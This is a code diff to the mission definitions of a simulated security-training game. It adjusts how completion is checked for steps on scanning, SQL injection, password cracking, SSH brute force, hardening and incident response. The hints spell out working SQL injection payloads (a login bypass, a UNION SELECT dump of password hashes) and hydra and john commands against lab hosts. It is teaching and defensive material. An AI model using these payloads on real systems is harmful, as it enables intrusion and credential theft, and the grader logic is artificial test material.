@@ -30,9 +30,9 @@ add({
   },
   steps: [
     { do: 'Print your current folder, then list what is in it.', hint: 'pwd shows where you are. ls lists files.', check: (p) => p.ran(/\bpwd\b/) && p.ran(/\bls\b/) },
-    { do: 'Read welcome.txt.', hint: 'cat welcome.txt', check: (p) => p.out(/Welcome to TAyriBox/, /cat/) },
-    { do: 'Go into the notes folder and read day1.md.', hint: 'cd notes, then cat day1.md', check: (p) => p.out(/hidden file/, /cat/) },
-    { do: 'List hidden files in your home folder and read the hidden one.', hint: 'ls -la ~ shows dotfiles. Then cat ~/.secret', check: (p) => p.out(/the flag is/i, /cat|less|more/) },
+    { do: 'Read welcome.txt.', hint: 'cat welcome.txt', check: (p) => p.out(/Welcome to TAyriBox/) },
+    { do: 'Go into the notes folder and read day1.md.', hint: 'cd notes, then cat day1.md', check: (p) => p.out(/hidden file/) },
+    { do: 'List hidden files in your home folder and read the hidden one.', hint: 'ls -la ~ shows dotfiles. Then cat ~/.secret', check: (p) => p.out(/the flag is/i) },
     { do: 'Submit the flag.', hint: 'submit FLAG{...}', check: (p) => p.flag(this?._flag) || p.flags.size > 0 },
   ],
 });
@@ -53,8 +53,8 @@ add({
     return { entry: { host: 'tayri', user: 'learner' } };
   },
   steps: [
-    { do: 'Count how many lines are in access.log.', hint: 'wc -l access.log', check: (p) => p.ran(/wc .*access\.log/) },
-    { do: 'Show only the lines where someone was blocked with a 403.', hint: 'grep " 403 " access.log', check: (p) => p.out(/403/, /grep/) },
+    { do: 'Count how many lines are in access.log.', hint: 'wc -l access.log', check: (p) => p.ran(/\bwc\b.*access\.log|access\.log.*\|\s*wc\b/) },
+    { do: 'Show only the lines where someone was blocked with a 403.', hint: 'grep " 403 " access.log', check: (p) => p.out(/ 403 /, /403/) },
     { do: 'List every IP address that appears, with a count, busiest first.', hint: "awk '{print $1}' access.log | sort | uniq -c | sort -rn", check: (p) => p.out(/\d+\s+203\.0\.113\.66/, /uniq|sort/) },
     { do: 'Read HINT.txt and submit the flag.', hint: 'cat HINT.txt, then submit FLAG{...}', check: (p) => p.flags.size > 0 },
   ],
@@ -74,7 +74,7 @@ add({
     return { entry: { host: 'tayri', user: 'learner' } };
   },
   steps: [
-    { do: 'Find every live host in 10.10.10.0/24 (a ping sweep, no port scan yet).', hint: 'nmap -sn 10.10.10.0/24', check: (p) => p.okRan(/nmap .*-sn .*10\.10\.10\.0\/24/) && p.out(/10\.10\.10\.30/) },
+    { do: 'Find every live host in 10.10.10.0/24 (a ping sweep, no port scan yet).', hint: 'nmap -sn 10.10.10.0/24', check: (p) => p.out(/10\.10\.10\.30[\s\S]*10\.10\.10\.40/, /nmap\b.*\s-s[nP]\b/) },
     { do: 'Scan web01 (10.10.10.20) and identify the software and version on each open port.', hint: 'nmap -sV 10.10.10.20', check: (p) => p.out(/80\/tcp\s+open[\s\S]*nginx/, /nmap/) && p.out(/OpenSSH/, /nmap/) },
     { do: 'The database on db01 has MySQL, but is it reachable from outside? Scan port 3306 on 10.10.10.40.', hint: 'nmap -p 3306 10.10.10.40 — a service bound to 127.0.0.1 shows closed from the network.', check: (p) => p.out(/3306\/tcp\s+(closed|filtered)/, /nmap/) },
     { do: 'The web shop left a note in its home page source. Fetch the page and read the HTML comment, then submit the flag.', hint: 'curl -s http://10.10.10.20/ and look for a line starting with <!--', check: (p) => p.flags.size > 0 },
@@ -97,7 +97,7 @@ add({
   steps: [
     { do: "Visit the products page with a category, then add a single quote to the category to break the query. Get the app to print a SQL error.", hint: `curl -s "http://shop.tayri.lab/products?category=bags'"`, check: (p) => p.out(/SQL error/, /curl/) },
     { do: "Log in as admin without knowing the password. Send user=  admin' -- -  and any password.", hint: `curl -s -i -d "user=admin' -- -&pass=x" http://shop.tayri.lab/login  — the -- comments out the password check. A 302 redirect means it worked.`, check: (p) => p.out(/Location: \/admin|^HTTP.*302/m, /login/) },
-    { do: "Dump every user name and password hash through the products page using UNION SELECT.", hint: `curl -s "http://shop.tayri.lab/products?category=x' UNION SELECT name,password,role FROM users -- -"`, check: (p) => p.out(/[a-f0-9]{32}/, /UNION SELECT/i) },
+    { do: "Dump every user name and password hash through the products page using UNION SELECT.", hint: `curl -s "http://shop.tayri.lab/products?category=x' UNION SELECT name,password,role FROM users -- -"`, check: (p) => p.out(/[a-f0-9]{32}/, /UNION/i) },
     { do: 'Crack the admin hash you found (it is MD5) with john and the common wordlist.', hint: 'Save the hash to a file: echo "admin:THEHASH" > h.txt  then  john --format=raw-md5 --wordlist=/usr/share/wordlists/common.txt h.txt', check: (p) => p.out(new RegExp(p._mission?._admin || 'autumn'), /john|hashcat/) || p.w.data._cracked },
     { do: 'Log into the admin area properly with the cracked password and read the flag, then submit it.', hint: `curl to /login with the real password, keep the session cookie, then curl /admin with -b "session=..."`, check: (p) => p.flags.size > 0 },
   ],
@@ -117,7 +117,7 @@ add({
     return { entry: { host: 'tayri', user: 'learner' } };
   },
   steps: [
-    { do: 'Confirm SSH is open on the shop host.', hint: 'nmap -p 22 shop.tayri.lab', check: (p) => p.out(/22\/tcp\s+open/, /nmap/) },
+    { do: 'Confirm SSH is open on the shop host.', hint: 'nmap -p 22 shop.tayri.lab', check: (p) => (p.out(/22\/tcp\s+open/, /nmap/) || p.out(/22 \(ssh\) open/, /nc /)) },
     { do: 'Guess the password for the user "deploy" over SSH with hydra and the common wordlist.', hint: 'hydra -l deploy -P /usr/share/wordlists/common.txt ssh://shop.tayri.lab', check: (p) => p.out(/login:\s*deploy\s+password:/, /hydra/) },
     { do: 'Log in over SSH as deploy with the password you found.', hint: 'ssh deploy@shop.tayri.lab — type the password when asked.', check: (p) => p.asUser('deploy', /./) && p.cmds.some((c) => c.now?.host === 'web01') },
     { do: 'Read user.txt in the deploy home folder and submit the flag.', hint: 'cat ~/user.txt once you are logged in', check: (p) => p.flags.size > 0 },
@@ -157,10 +157,10 @@ add({
     return { entry: { host: 'soc', user: 'analyst' }, autorun: 'ssh ops@web01' };
   },
   steps: [
-    { do: 'Log into web01 as ops from your console. Read the current SSH settings.', hint: 'ssh ops@web01, then: sudo cat /etc/ssh/sshd_config', check: (p) => p.onHost('web01', /sshd_config/) },
+    { do: 'Log into web01 as ops from your console. Read the current SSH settings.', hint: 'ssh ops@web01, then: sudo cat /etc/ssh/sshd_config', check: (p) => (p.onHost('web01', /sshd_config/) || p.out(/^PermitRootLogin/m)) },
     { do: 'Turn off root login over SSH (set PermitRootLogin to no).', hint: `sudo sed -i 's/^PermitRootLogin yes/PermitRootLogin no/' /etc/ssh/sshd_config`, check: (p) => p.conf('web01', 'permitrootlogin') === 'no' },
     { do: 'Require SSH keys: turn PasswordAuthentication off.', hint: `sudo sed -i 's/^PasswordAuthentication yes/PasswordAuthentication no/' /etc/ssh/sshd_config`, check: (p) => p.conf('web01', 'passwordauthentication') === 'no' },
-    { do: 'Restart SSH so the changes take effect.', hint: 'sudo systemctl restart ssh', check: (p) => p.onHost('web01', /systemctl restart ssh|service ssh restart/) },
+    { do: 'Restart SSH so the changes take effect.', hint: 'sudo systemctl restart ssh', check: (p) => { const h = p.host('web01'), live = h?.sshConf || {}; return h?.svc.ssh?.active && live.permitrootlogin === 'no' && live.passwordauthentication === 'no'; } },
     { do: 'Set the firewall to deny incoming by default, then allow only 22 and 443, and enable it.', hint: 'sudo ufw default deny incoming; sudo ufw allow 22; sudo ufw allow 443; sudo ufw enable', check: (p) => { const h = p.host('web01'); return h?.fw.on && h.fw.def === 'deny' && h.fw.rules.some((r) => r.port === '22' && r.act === 'allow') && h.fw.rules.some((r) => r.port === '443' && r.act === 'allow'); } },
     { do: 'The host writes the flag once it is hardened. Read /root/REWARD.txt and submit it.', hint: 'sudo cat /root/REWARD.txt', check: (p) => p.flags.size > 0 },
   ],
@@ -193,14 +193,14 @@ add({
     { do: 'In the Log Search panel, find the failed SSH logins. Which single IP is responsible for a flood of them? Search: type:ssh_fail | count by ip > 5 in 60s', hint: 'Open the Log Search window from the bar. The count query groups by IP and shows which one crosses the threshold.', check: (p) => p.marks.foundBadIp },
     { do: 'Confirm that same IP eventually logged in successfully. Search: type:ssh_ok ip:203.0.113.66', hint: 'A successful login from the same address that was guessing is a breach.', check: (p) => p.marks.foundBreach },
     { do: 'See what they did after: search for privesc and for a new user being created (type:privesc  and  type:useradd).', hint: 'They became root and added a hidden account called support.', check: (p) => p.marks.foundPost },
-    { do: 'Log into web01 as ops and block the attacker IP at the firewall.', hint: 'ssh ops@web01, then: sudo ufw deny from 203.0.113.66 ; sudo ufw enable', check: (p) => p.banned('web01', '203.0.113.66') || p.host('web01')?.fw.rules.some((r) => r.from.includes('203.0.113.66') && r.act === 'deny') },
+    { do: 'Log into web01 as ops and block the attacker IP at the firewall.', hint: 'ssh ops@web01, then: sudo ufw deny from 203.0.113.66 ; sudo ufw enable', check: (p) => p.banned('web01', '203.0.113.66') || p.host('web01')?.fw.rules.some((r) => r.from.includes('203.0.113.66') && (r.act === 'deny' || r.act === 'reject')) },
     { do: 'Read /root/incident-reward.txt on web01 and submit the flag.', hint: 'sudo cat /root/incident-reward.txt', check: (p) => p.flags.size > 0 },
   ],
   onLogQuery(q, res, p) {
-    if (/type:ssh_fail/.test(q) && res.alerts?.length) p.marks.foundBadIp = true;
-    if (/type:ssh_ok/.test(q) && res.hits.some((e) => e.ip === '203.0.113.66')) p.marks.foundBreach = true;
-    if (/type:privesc/.test(q) && res.hits.length) p.marks._priv = true;
-    if (/type:useradd/.test(q) && res.hits.length) p.marks._user = true;
+    if (res.groups && res.alerts?.some((a) => a.key === '203.0.113.66' && a.events.some((e) => e.type === 'ssh_fail'))) p.marks.foundBadIp = true;
+    if (q && res.hits.some((e) => e.type === 'ssh_ok' && e.ip === '203.0.113.66') && !res.hits.some((e) => e.type === 'ssh_fail')) p.marks.foundBreach = true;
+    if (/privesc/i.test(q) && res.hits.length) p.marks._priv = true;
+    if (/useradd|new user/i.test(q) && res.hits.length) p.marks._user = true;
     p.marks.foundPost = p.marks._priv && p.marks._user;
   },
 });
@@ -222,10 +222,10 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
     return { entry: { host: 'tayri', user: 'learner' }, note: 'You have both your attacker machine and ops access (ssh ops@shop.tayri.lab) to fix it.' };
   },
   steps: [
-    { do: 'First, prove the hole is real: dump the users table with UNION SELECT through the products page.', hint: `curl -s "http://shop.tayri.lab/products?category=x' UNION SELECT name,password,role FROM users -- -"`, check: (p) => p.out(/[a-f0-9]{32}|admin/, /UNION SELECT/i) },
-    { do: 'Log into the shop host as ops and open /etc/shop/shop.conf.', hint: 'ssh ops@shop.tayri.lab, then sudo cat /etc/shop/shop.conf', check: (p) => p.onHost('web01', /shop\.conf/) },
+    { do: 'First, prove the hole is real: dump the users table with UNION SELECT through the products page.', hint: `curl -s "http://shop.tayri.lab/products?category=x' UNION SELECT name,password,role FROM users -- -"`, check: (p) => p.out(/[a-f0-9]{32}/, /UNION/i) },
+    { do: 'Log into the shop host as ops and open /etc/shop/shop.conf.', hint: 'ssh ops@shop.tayri.lab, then sudo cat /etc/shop/shop.conf', check: (p) => (p.onHost('web01', /shop\.conf/) || p.out(/^unsafe_sql/m)) },
     { do: 'Turn off the unsafe query builder: set unsafe_sql to no. Then set escape_html to yes and check_invoice_owner to yes, and ping_tool to off.', hint: `Use sed, e.g. sudo sed -i 's/unsafe_sql = yes/unsafe_sql = no/' /etc/shop/shop.conf  (repeat for the others), or edit with: sudo nano /etc/shop/shop.conf`, check: (p) => { const c = p.host('web01')?.parseConf('/etc/shop/shop.conf') || {}; return c.unsafe_sql === 'no' && c.escape_html === 'yes' && c.check_invoice_owner === 'yes'; } },
-    { do: 'Restart nginx so the new settings load.', hint: 'sudo systemctl restart nginx', check: (p) => p.onHost('web01', /systemctl restart nginx|service nginx restart/) },
+    { do: 'Restart nginx so the new settings load.', hint: 'sudo systemctl restart nginx', check: (p) => { const h = p.host('web01'); return !!h?.svc.nginx?.active && !!h.site && !h.site.vuln.sqli; } },
     { do: 'Run the same UNION SELECT attack again from your attacker machine. It must no longer dump data.', hint: `The earlier curl should now return normal rows or nothing, not the users table.`, check: (p) => { const h = p.host('web01'); return h?.site && !h.site.vuln.sqli; } },
     { do: 'Read /root/patched-flag.txt and submit the flag.', hint: 'sudo cat /root/patched-flag.txt', check: (p) => p.flags.size > 0 },
   ],
